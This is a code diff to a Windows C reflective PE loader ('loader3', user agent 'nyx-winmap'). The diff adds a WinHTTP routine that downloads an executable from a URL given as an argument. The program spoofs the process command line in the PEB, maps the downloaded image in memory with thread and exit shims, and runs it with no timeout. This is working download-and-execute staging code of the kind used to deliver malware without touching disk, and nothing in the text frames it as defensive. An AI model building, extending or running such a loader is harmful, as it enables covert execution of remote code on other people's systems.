@@ -1,21 +1,12 @@
 
 
-
-
-
-
-
-
-
-
-
-
-
 #include <windows.h>
 #include <stdio.h>
 #include <stdlib.h>
 #include <fcntl.h>
 #include <io.h>
+#include <winhttp.h>
+#pragma comment(lib, "winhttp.lib")
 
 static BYTE *g_base;
 static IMAGE_TLS_DIRECTORY64 *g_tls;
@@ -55,8 +46,6 @@ static void arm_slot_clear(void);
 static void clear_my_slot(void) {
     if (g_tls_ready && g_tls) ((PVOID *)__readgsqword(0x58))[g_tls_index] = NULL;
 }
-
-
 
 static void WINAPI ShimExitProcess(UINT code) {
     arm_slot_clear();
@@ -223,8 +212,6 @@ static DWORD WINAPI ThreadStart(LPVOID p) {
     return copy.fn(copy.arg);
 }
 
-
-
 static HANDLE WINAPI ShimCreateThread(LPSECURITY_ATTRIBUTES sa, SIZE_T stack,
                                       LPTHREAD_START_ROUTINE fn, LPVOID arg,
                                       DWORD flags, LPDWORD id) {
@@ -278,8 +265,6 @@ static DWORD WINAPI Runner(LPVOID p) {
 
 static WCHAR g_cmdline[2048];
 
-
-
 static void set_payload_cmdline(int argc, char **argv) {
     int n = 0;
     n += MultiByteToWideChar(CP_ACP, 0, argv[1], -1, g_cmdline, 1000);
@@ -297,17 +282,85 @@ static void set_payload_cmdline(int argc, char **argv) {
     cl->MaximumLength = (USHORT)((n + 1) * sizeof(WCHAR));
 }
 
+
+static BYTE *fetch_url(const char *url, long *out_size) {
+    char full[2048];
+    if (strncmp(url, "http://", 7) != 0 && strncmp(url, "https://", 8) != 0) {
+        snprintf(full, sizeof(full), "https://%s", url);
+        url = full;
+    }
+    WCHAR wurl[2048];
+    int wl = MultiByteToWideChar(CP_UTF8, 0, url, -1, wurl, 2048);
+    if (wl <= 0) { printf("bad url\n"); return NULL; }
+    WCHAR host[256], path[2048];
+    URL_COMPONENTS uc;
+    ZeroMemory(&uc, sizeof(uc));
+    uc.dwStructSize = sizeof(uc);
+    uc.lpszHostName = host;
+    uc.dwHostNameLength = 256;
+    uc.lpszUrlPath = path;
+    uc.dwUrlPathLength = 2048;
+    if (!WinHttpCrackUrl(wurl, 0, 0, &uc)) { printf("bad url\n"); return NULL; }
+    HINTERNET ses = WinHttpOpen(L"nyx-winmap/1.0", WINHTTP_ACCESS_TYPE_DEFAULT_PROXY,
+                                WINHTTP_NO_PROXY_NAME, WINHTTP_NO_PROXY_BYPASS, 0);
+    if (!ses) { printf("winhttp open failed %lu\n", GetLastError()); return NULL; }
+    DWORD policy = WINHTTP_OPTION_REDIRECT_POLICY_ALWAYS;
+    WinHttpSetOption(ses, WINHTTP_OPTION_REDIRECT_POLICY, &policy, sizeof(policy));
+    HINTERNET conn = WinHttpConnect(ses, host, uc.nPort, 0);
+    if (!conn) { printf("connect failed %lu\n", GetLastError()); WinHttpCloseHandle(ses); return NULL; }
+    DWORD flags = uc.nScheme == INTERNET_SCHEME_HTTPS ? WINHTTP_FLAG_SECURE : 0;
+    HINTERNET req = WinHttpOpenRequest(conn, L"GET", path, NULL, WINHTTP_NO_REFERER,
+                                       WINHTTP_DEFAULT_ACCEPT_TYPES, flags);
+    if (!req) { printf("request failed %lu\n", GetLastError()); WinHttpCloseHandle(conn); WinHttpCloseHandle(ses); return NULL; }
+    BOOL ok = WinHttpSendRequest(req, WINHTTP_NO_ADDITIONAL_HEADERS, 0, WINHTTP_NO_REQUEST_DATA, 0, 0, 0)
+              && WinHttpReceiveResponse(req, NULL);
+    if (!ok) { printf("fetch failed %lu\n", GetLastError()); WinHttpCloseHandle(req); WinHttpCloseHandle(conn); WinHttpCloseHandle(ses); return NULL; }
+    DWORD status = 0, sl = sizeof(status);
+    WinHttpQueryHeaders(req, WINHTTP_QUERY_STATUS_CODE | WINHTTP_QUERY_FLAG_NUMBER,
+                        WINHTTP_HEADER_NAME_BY_INDEX, &status, &sl, WINHTTP_NO_HEADER_INDEX);
+    if (status != 200) { printf("http %lu\n", (unsigned long)status); WinHttpCloseHandle(req); WinHttpCloseHandle(conn); WinHttpCloseHandle(ses); return NULL; }
+    size_t cap = 1 << 20, len = 0;
+    BYTE *buf = malloc(cap);
+    DWORD got = 0;
+    for (;;) {
+        if (cap - len < 65536) { cap *= 2; buf = realloc(buf, cap); }
+        if (!WinHttpReadData(req, buf + len, (DWORD)(cap - len), &got)) { printf("read failed %lu\n", GetLastError()); free(buf); buf = NULL; break; }
+        if (got == 0) break;
+        len += got;
+    }
+    WinHttpCloseHandle(req);
+    WinHttpCloseHandle(conn);
+    WinHttpCloseHandle(ses);
+    if (buf) *out_size = (long)len;
+    return buf;
+}
+
 int main(int argc, char **argv) {
     const char *payload = argc >= 2 ? argv[1] : getenv("MAP");
-    if (!payload) { printf("usage: loader3 <pe> | MAP=<pe> loader3\n"); return 1; }
-    if (argc >= 2 && strcmp(payload, "-") != 0) set_payload_cmdline(argc, argv);
+    if (!payload) payload = "-";
+    int is_url = strncmp(payload, "http://", 7) == 0 || strncmp(payload, "https://", 8) == 0 ||
+                 (strchr(payload, '.') && strchr(payload, '/') && strncmp(payload, "/", 1) != 0 &&
+                  strncmp(payload, ".", 1) != 0 && strncmp(payload, "\\", 1) != 0);
+    if (argc >= 2 && strcmp(payload, "-") != 0 && !is_url) set_payload_cmdline(argc, argv);
+    if (is_url) {
+        g_cmdline[0] = L'n'; g_cmdline[1] = L'y'; g_cmdline[2] = L'x'; g_cmdline[3] = 0;
+        BYTE *peb = (BYTE *)__readgsqword(0x60);
+        BYTE *pp = *(BYTE **)(peb + 0x20);
+        MY_UNICODE_STRING *cl = (MY_UNICODE_STRING *)(pp + 0x70);
+        cl->Buffer = g_cmdline;
+        cl->Length = (USHORT)(3 * sizeof(WCHAR));
+        cl->MaximumLength = (USHORT)(4 * sizeof(WCHAR));
+    }
     real_CreateThread = (fnCreateThread)GetProcAddress(GetModuleHandleA("kernel32.dll"), "CreateThread");
     real_ExitProcess = (fnExit)GetProcAddress(GetModuleHandleA("kernel32.dll"), "ExitProcess");
     real_ExitThread = (fnExit)GetProcAddress(GetModuleHandleA("kernel32.dll"), "ExitThread");
     AddVectoredExceptionHandler(1, CrashHandler);
     long size = 0;
     BYTE *data = NULL;
-    if (strcmp(payload, "-") == 0) {
+    if (is_url) {
+        data = fetch_url(payload, &size);
+        if (!data) return 1;
+    } else if (strcmp(payload, "-") == 0) {
         
         _setmode(_fileno(stdin), _O_BINARY);
         size_t cap = 1 << 20, len = 0, n;
@@ -367,7 +420,7 @@ int main(int argc, char **argv) {
     HANDLE t = real_CreateThread(NULL, 0, Runner, entry, 0, NULL);
     printf("thread=%p err=%lu\n", t, GetLastError());
     fflush(stdout);
-    WaitForSingleObject(t, getenv("WAITMS") ? (DWORD)atoi(getenv("WAITMS")) : 20000);
+    WaitForSingleObject(t, getenv("WAITMS") ? (DWORD)atoi(getenv("WAITMS")) : INFINITE);
     clear_my_slot();
     printf("end\n");
     return 0;
